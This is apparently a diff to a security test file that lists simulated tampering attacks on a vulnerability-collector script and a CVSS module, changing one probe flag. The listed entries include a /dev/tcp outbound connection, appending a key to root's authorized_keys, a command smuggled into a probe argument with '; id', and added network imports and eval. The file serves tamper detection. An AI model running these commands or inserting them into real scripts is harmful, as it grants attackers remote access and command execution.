@@ -14,7 +14,7 @@ ATTACKS = {
     "collector /dev/tcp": ("fleetvuln/collectors/collect.sh", "append", 'exec 3<>/dev/tcp/192.0.2.1/443\n'),
     "collector writes a file": ("fleetvuln/collectors/collect.sh", "append", 'echo key >> /root/.ssh/authorized_keys\n'),
     "probe with payload args": ("fleetvuln/collectors/collect.sh", "replace",
-                                ("nginx|nginx|-v", "nginx|nginx|-v; id")),
+                                ("nginx|nginx|-V", "nginx|nginx|-V; id")),
     "new dependency": ("fleetvuln/cvss.py", "append", "import requests\n"),
     "network from a new file": ("fleetvuln/cvss.py", "append", "import urllib.request\n"),
     "eval": ("fleetvuln/cvss.py", "append", "eval('1')\n"),
